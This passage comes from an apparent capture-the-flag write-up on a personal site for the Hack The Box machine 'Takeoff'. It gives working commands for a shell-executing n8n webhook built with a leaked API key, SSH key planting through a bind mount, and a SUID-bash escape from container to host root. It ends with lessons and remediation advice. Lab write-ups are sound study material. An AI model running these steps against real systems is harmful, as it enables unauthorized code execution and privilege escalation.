+curl<span class="w"> </span>-s<span class="w"> </span>-b<span class="w"> </span>cookies.txt<span class="w"> </span><span class="s2">&quot;http://takeoff.htb/api/check-in&quot;</span><span class="w"> </span>--data-urlencode<span class="w"> </span><span class="s2">&quot;gate=A1&quot;</span><span class="w"> </span>--data-urlencode<span class="w"> </span><span class="s2">&quot;qr_data=</span><span class="nv">$QR</span><span class="s2">&quot;</span><span class="w"> </span>-o<span class="w"> </span>/dev/null
+rf<span class="w"> </span>/tmp/o
+</code></pre></div>
+
+<p>Host recon as www-data:</p>
+<div class="highlight"><pre><span></span><code>hostname → takeoff.htb        # this IS the host, not a container
+ss -ltnp  → 127.0.0.1:3000 (htb-air)   127.0.0.1:5678 (n8n)   127.0.0.1:3306 (mysql)   :22   :80
+ip -4 addr → eth0 10.129.X.X ; docker0 172.17.0.1 ; br-... 172.18.0.1   # containers present
+</code></pre></div>
+
+<hr />
+<h2 id="4-www-data-root-in-the-n8n-container">4. www-data → root in the n8n container</h2>
+<p><code>127.0.0.1:5678</code> is <strong>n8n</strong> (workflow automation). We already leaked <code>N8N_API_KEY</code>, which authorizes the n8n <strong>public REST API</strong> via the <code>X-N8N-API-KEY</code> header.</p>
+<div class="highlight"><pre><span></span><code><span class="nv">K</span><span class="o">=</span><span class="s1">&#39;[JWT_REDACTED]&#39;</span>
+<span class="nv">A</span><span class="o">=</span>http://127.0.0.1:5678/api/v1
+curl<span class="w"> </span>-s<span class="w"> </span>-H<span class="w"> </span><span class="s2">&quot;X-N8N-API-KEY: </span><span class="nv">$K</span><span class="s2">&quot;</span><span class="w"> </span><span class="s2">&quot;</span><span class="nv">$A</span><span class="s2">/workflows&quot;</span><span class="w">   </span><span class="c1"># lists workflows → key works</span>
+</code></pre></div>
+
+<p><strong>Idea:</strong> n8n's <strong>Execute Command</strong> node runs shell commands on the n8n host (the container) as its user — which here is <strong>root</strong>. Build a workflow <code>Webhook → executeCommand</code>, activate it, then hit the webhook to trigger execution.</p>
+<blockquote>
+<p>All of this runs <em>through</em> the www-data command loop (<code>rce.sh</code>), since n8n is bound to localhost. Watch out: the box's <code>sh</code> is <strong>dash</strong> — <code>read -d</code> and bashisms fail; write JSON bodies via heredocs to files and POST with <code>--data-binary @file</code>.</p>
+</blockquote>
+<p>Reusable exec webhook (command driven by a query param; the expression sandbox blocks <code>Buffer</code>, so pass the command raw and URL-encode it):</p>
+<div class="highlight"><pre><span></span><code><span class="p">{</span><span class="nt">&quot;name&quot;</span><span class="p">:</span><span class="s2">&quot;cx&quot;</span><span class="p">,</span><span class="nt">&quot;nodes&quot;</span><span class="p">:[</span>
+<span class="w">  </span><span class="p">{</span><span class="nt">&quot;parameters&quot;</span><span class="p">:{</span><span class="nt">&quot;httpMethod&quot;</span><span class="p">:</span><span class="s2">&quot;GET&quot;</span><span class="p">,</span><span class="nt">&quot;path&quot;</span><span class="p">:</span><span class="s2">&quot;cx9&quot;</span><span class="p">,</span><span class="nt">&quot;responseMode&quot;</span><span class="p">:</span><span class="s2">&quot;lastNode&quot;</span><span class="p">},</span>
+<span class="w">   </span><span class="nt">&quot;name&quot;</span><span class="p">:</span><span class="s2">&quot;Webhook&quot;</span><span class="p">,</span><span class="nt">&quot;type&quot;</span><span class="p">:</span><span class="s2">&quot;n8n-nodes-base.webhook&quot;</span><span class="p">,</span><span class="nt">&quot;typeVersion&quot;</span><span class="p">:</span><span class="mi">1</span><span class="p">,</span><span class="nt">&quot;position&quot;</span><span class="p">:[</span><span class="mi">0</span><span class="p">,</span><span class="mi">0</span><span class="p">],</span><span class="nt">&quot;webhookId&quot;</span><span class="p">:</span><span class="s2">&quot;cx9&quot;</span><span class="p">,</span>
+<span class="w">   </span><span class="nt">&quot;id&quot;</span><span class="p">:</span><span class="s2">&quot;cccccccc-0000-0000-0000-000000000001&quot;</span><span class="p">},</span>
+<span class="w">  </span><span class="p">{</span><span class="nt">&quot;parameters&quot;</span><span class="p">:{</span><span class="nt">&quot;command&quot;</span><span class="p">:</span><span class="s2">&quot;={{ $json.query.q }}&quot;</span><span class="p">},</span>
+<span class="w">   </span><span class="nt">&quot;name&quot;</span><span class="p">:</span><span class="s2">&quot;Exec&quot;</span><span class="p">,</span><span class="nt">&quot;type&quot;</span><span class="p">:</span><span class="s2">&quot;n8n-nodes-base.executeCommand&quot;</span><span class="p">,</span><span class="nt">&quot;typeVersion&quot;</span><span class="p">:</span><span class="mi">1</span><span class="p">,</span><span class="nt">&quot;position&quot;</span><span class="p">:[</span><span class="mi">220</span><span class="p">,</span><span class="mi">0</span><span class="p">],</span>
+<span class="w">   </span><span class="nt">&quot;id&quot;</span><span class="p">:</span><span class="s2">&quot;cccccccc-0000-0000-0000-000000000002&quot;</span><span class="p">}],</span>
+<span class="w"> </span><span class="nt">&quot;connections&quot;</span><span class="p">:{</span><span class="nt">&quot;Webhook&quot;</span><span class="p">:{</span><span class="nt">&quot;main&quot;</span><span class="p">:[[{</span><span class="nt">&quot;node&quot;</span><span class="p">:</span><span class="s2">&quot;Exec&quot;</span><span class="p">,</span><span class="nt">&quot;type&quot;</span><span class="p">:</span><span class="s2">&quot;main&quot;</span><span class="p">,</span><span class="nt">&quot;index&quot;</span><span class="p">:</span><span class="mi">0</span><span class="p">}]]}},</span><span class="nt">&quot;settings&quot;</span><span class="p">:{}}</span>
+</code></pre></div>
+
+<div class="highlight"><pre><span></span><code><span class="c1"># create → activate → trigger   (run inside rce.sh)</span>
+<span class="nv">R</span><span class="o">=</span><span class="k">$(</span>curl<span class="w"> </span>-s<span class="w"> </span>-H<span class="w"> </span><span class="s1">&#39;Content-Type: application/json&#39;</span><span class="w"> </span>-H<span class="w"> </span><span class="s2">&quot;X-N8N-API-KEY: </span><span class="nv">$K</span><span class="s2">&quot;</span><span class="w"> </span>-X<span class="w"> </span>POST<span class="w"> </span><span class="s2">&quot;</span><span class="nv">$A</span><span class="s2">/workflows&quot;</span><span class="w"> </span>--data-binary<span class="w"> </span>@/tmp/cx.json<span class="k">)</span>
+<span class="nv">ID</span><span class="o">=</span><span class="k">$(</span><span class="nb">echo</span><span class="w"> </span><span class="s2">&quot;</span><span class="nv">$R</span><span class="s2">&quot;</span><span class="w"> </span><span class="p">|</span><span class="w"> </span>grep<span class="w"> </span>-o<span class="w"> </span><span class="s1">&#39;&quot;id&quot;:&quot;[^&quot;]*&quot;&#39;</span><span class="w"> </span><span class="p">|</span><span class="w"> </span>head<span class="w"> </span>-1<span class="w"> </span><span class="p">|</span><span class="w"> </span>sed<span class="w"> </span><span class="s1">&#39;s/.*:&quot;//;s/&quot;//&#39;</span><span class="k">)</span><span class="w">   </span><span class="c1"># top-level id = FIRST &quot;id&quot;</span>
+curl<span class="w"> </span>-s<span class="w"> </span>-H<span class="w"> </span><span class="s2">&quot;X-N8N-API-KEY: </span><span class="nv">$K</span><span class="s2">&quot;</span><span class="w"> </span>-X<span class="w"> </span>POST<span class="w"> </span><span class="s2">&quot;</span><span class="nv">$A</span><span class="s2">/workflows/</span><span class="nv">$ID</span><span class="s2">/activate&quot;</span><span class="w"> </span>&gt;/dev/null
+
+curl<span class="w"> </span>-s<span class="w"> </span>-G<span class="w"> </span><span class="s2">&quot;http://127.0.0.1:5678/webhook/cx9&quot;</span><span class="w"> </span>--data-urlencode<span class="w"> </span><span class="s1">&#39;q=id; hostname&#39;</span>
+<span class="c1"># {&quot;exitCode&quot;:0,&quot;stdout&quot;:&quot;uid=0(root) gid=0(root) groups=0(root)\nf1bfbbddcdd4&quot;}   ★ ROOT in container</span>
+</code></pre></div>
+
+<blockquote>
+<p>Gotchas that waste time: (a) extract the <strong>workflow</strong> id = the <em>first</em> <code>"id"</code> in the response, not a node id (greedy regex bites you); (b) special chars in the <code>command</code> break the JSON — use the query-param pattern or base64; (c) <code>executeCommand</code> works fine here (not disabled), earlier "Error in workflow" was just malformed JSON.</p>
+</blockquote>
+<hr />
+<h2 id="5-container-root-kpark-user-flag">5. Container root → kpark (user flag)</h2>
+<p>Inspect the container root's home — and notice the ownership:</p>
+<div class="highlight"><pre><span></span><code>curl<span class="w"> </span>-s<span class="w"> </span>-G<span class="w"> </span><span class="s2">&quot;http://127.0.0.1:5678/webhook/cx9&quot;</span><span class="w"> </span>--data-urlencode<span class="w"> </span><span class="s1">&#39;q=ls -la /root; cat /root/user.txt&#39;</span>
+</code></pre></div>
+
+<div class="highlight"><pre><span></span><code>drwx------ 4 1001 1001 ... .            # /root owned by uid 1001 (= kpark on the host!)
+-rw-r----- 1 root 1001 33 ... user.txt
+</code></pre></div>
+
+<p><code>/root</code> inside the container is a <strong>bind mount of the host's <code>/home/kpark</code></strong>, and there is <strong>no user-namespace remap</strong> (container uid 0 == host uid 0). So:</p>
+<div class="highlight"><pre><span></span><code>★ USER FLAG  =  cat /root/user.txt   →  HTB{user_flag_redacted}
+</code></pre></div>
+
+<p><strong>Get a real shell as kpark</strong> by dropping an SSH key into the mount:</p>
+<div class="highlight"><pre><span></span><code><span class="c1"># container root writes authorized_keys  (= host /home/kpark/.ssh/authorized_keys)</span>
+<span class="nv">q</span><span class="o">=</span><span class="s1">&#39;mkdir -p /root/.ssh; echo &lt;PUBKEY_B64&gt; | base64 -d &gt; /root/.ssh/authorized_keys; chmod 700 /root/.ssh; chmod 600 /root/.ssh/authorized_keys&#39;</span>
+<span class="c1"># sshd StrictModes rejects a root-owned key file in kpark&#39;s home → chown it to kpark:</span>
+<span class="nv">q</span><span class="o">=</span><span class="s1">&#39;chown -R 1001:1001 /root/.ssh&#39;</span>
+
+ssh<span class="w"> </span>-i<span class="w"> </span>kpark_key<span class="w"> </span>kpark@takeoff.htb<span class="w"> </span><span class="s1">&#39;id&#39;</span><span class="w">   </span><span class="c1"># uid=1001(kpark) ... on takeoff.htb (the HOST)</span>
+</code></pre></div>
+
+<blockquote>
+<p><strong>Why the key had to be chowned:</strong> sshd's StrictModes accepts an <code>authorized_keys</code> owned by the user <strong>or</strong> root, <em>but</em> the whole path must be sane; here the simplest reliable fix is to make <code>.ssh</code>/<code>authorized_keys</code> owned by <code>kpark</code> (1001). After the chown, pubkey auth succeeds.</p>
+</blockquote>
+<hr />
+<h2 id="6-kpark-host-root-suid-bash-across-a-non-nosuid-bind-mount">6. kpark → host root — SUID bash across a non-<code>nosuid</code> bind mount</h2>
+<p><strong>The concept.</strong> The directory shared between the container and the host (<code>container:/root</code> ⇄ <code>host:/home/kpark</code>) is <strong>not</strong> mounted with <code>nosuid</code> on the host side, and uid 0 is identical on both sides. So:</p>
+<ol>
+<li>A <strong>host-compatible</strong> binary is placed in the shared dir <em>by the host user</em> (kpark), because the container's <code>/bin/bash</code> is <strong>musl/alpine</strong> and won't run on the <strong>glibc/Ubuntu</strong> host.</li>
+<li>The <strong>container root</strong> flips that same file to <strong>SUID root</strong> (<code>chown root:root; chmod 4755</code>) — the change is visible on the host because it's the same inode.</li>
+<li>The <strong>host user</strong> executes it; the SUID bit is honored (no <code>nosuid</code>), giving a <strong>root euid shell on the host</strong>.</li>
+</ol>
+<div class="highlight"><pre><span></span><code><span class="c1"># 1) as kpark (host): copy the HOST bash into the shared dir</span>
+ssh<span class="w"> </span>-i<span class="w"> </span>kpark_key<span class="w"> </span>kpark@takeoff.htb<span class="w"> </span><span class="s1">&#39;cp /bin/bash ~/rootbash&#39;</span>
+
+<span class="c1"># 2) as container root (via n8n webhook): set it SUID-root on the shared inode</span>
+curl<span class="w"> </span>-s<span class="w"> </span>-G<span class="w"> </span><span class="s2">&quot;http://127.0.0.1:5678/webhook/cx9&quot;</span><span class="w"> </span><span class="se">\</span>
+<span class="w">     </span>--data-urlencode<span class="w"> </span><span class="s1">&#39;q=chown root:root /root/rootbash &amp;&amp; chmod 4755 /root/rootbash &amp;&amp; ls -l /root/rootbash&#39;</span>
+<span class="c1">#   -rwsr-xr-x 1 root root ... /root/rootbash</span>
+
+<span class="c1"># 3) as kpark (host): run it with -p to keep euid=0</span>
+ssh<span class="w"> </span>-i<span class="w"> </span>kpark_key<span class="w"> </span>kpark@takeoff.htb<span class="w"> </span><span class="s1">&#39;/home/kpark/rootbash -p -c &quot;id; cat /root/root.txt&quot;&#39;</span>
+<span class="c1">#   uid=1001(kpark) gid=1001(kpark) euid=0(root) ...</span>
+<span class="c1">#   ★ ROOT FLAG  →  HTB{root_flag_redacted}</span>
+</code></pre></div>
+
+<blockquote>
+<p>Note <code>host /root</code> is <strong>not</strong> mounted into the container, so container-root can't read <code>root.txt</code> directly — you genuinely need a <em>host</em> root process. The SUID-bash-over-bind-mount trick is what bridges "root in the container" to "root on the host". <code>bash -p</code> prevents bash from dropping the elevated euid on startup.</p>
+</blockquote>
+<hr />
+<h2 id="7-lessons-dead-ends">7. Lessons &amp; dead ends</h2>
+<p><strong>Techniques practiced</strong>
+- Go <code>text/template</code> SSTI (vs Jinja), context/method enumeration via an error oracle.
+- Render-path divergence: injection visible only in a generated <strong>PDF</strong>, not the HTML.
+- Arbitrary file read → <strong>environment/secret leak</strong> (<code>/proc/self/environ</code>).
+- Reversing and <strong>forging a custom <code>encoding/gob</code> + HMAC-SHA256</strong> token byte-for-byte in Go.
+- <code>sh -c</code> command injection through a signed field once the signing key is known.
+- Abusing an internal automation service (<strong>n8n</strong>) via its <strong>public API key</strong> for code execution.
+- <strong>Container → host</strong> trust-boundary break: bind mount + shared uid 0 + missing <code>nosuid</code> → <strong>SUID bash</strong> privesc.</p>
+<p><strong>Dead ends to avoid (time sinks)</strong>
+- Treating the SSTI as a <em>browser</em> bug — it only fires in the PDF.
+- Trying to <strong>crack/brute</strong> the HMAC key — it's high-entropy and leak-only; get it from <code>environ</code>.
+- Hunting a background "gate-agent" to execute <code>NotifyCmd</code> — the executor is simply <code>POST /api/check-in</code>.
+- Copying the <strong>container's</strong> bash for the SUID step — wrong libc; copy the <strong>host's</strong> bash.
+- Any PHP/LFI/TFTP/LXD "walkthrough" for Takeoff is <strong>AI-generated SEO garbage</strong> describing a different box — ignore it.</p>
+<p><strong>Remediation</strong>
+- Never render user input through <code>text/template</code> without a locked context; never expose a <code>.File</code>-style method to templates.
+- Don't keep signing keys / API keys in the process environment of an internet-facing service; the moment a file-read exists, they're gone.
+- Authenticate the gate/check-in consumer and treat the signed token as data, not a command source; drop <code>NotifyCmd</code> entirely or run it via a fixed argv (no shell).
+- Mount bind-mounted host dirs <code>nosuid,nodev</code>; run n8n (and similar) as a non-root, user-namespaced container; scope/rotate the n8n API key.</p>
+<hr />
+<p><em>Chain: SSTI-in-PDF → env secret leak → forged gob+HMAC boarding pass (<code>NotifyCmd</code> RCE) → n8n API container-root → bind-mount <code>user.txt</code> + SSH key → SUID bash over non-<code>nosuid</code> mount → host root.</em></p>
+
+                <div class="writeup-footer-nav">
+                    
+                <a href="autopilot.html" class="wp-nav-link prev">
+                    <span class="wp-dir">&larr; previous writeup</span>
+                    <span class="wp-name">HTB — Autopilot</span>
+                </a>
+                    
+                </div>
+            </article>
+        </div>
+    </main>
+
+    <footer class="footer">
+        <div class="container footer-inner">
+            <div class="footer-left">
+                &copy; <span id="year">2026</span> <strong>Charnyl Adaro</strong> · built with intent, no frameworks.
+            </div>
+            <div class="footer-socials">
+                <a href="https://linkedin.com/in/charnyladaro" target="_blank" rel="noopener noreferrer" aria-label="LinkedIn"><i class="fab fa-linkedin"></i></a>
+                <a href="https://github.com/charnyladaro" target="_blank" rel="noopener noreferrer" aria-label="GitHub"><i class="fab fa-github"></i></a>
+                <a href="mailto:charnyladaro@gmail.com" aria-label="Email"><i class="fas fa-envelope"></i></a>
+            </div>
+        </div>
+    </footer>
+
+    <script src="../script.js"></script>
+</body>
+</html>
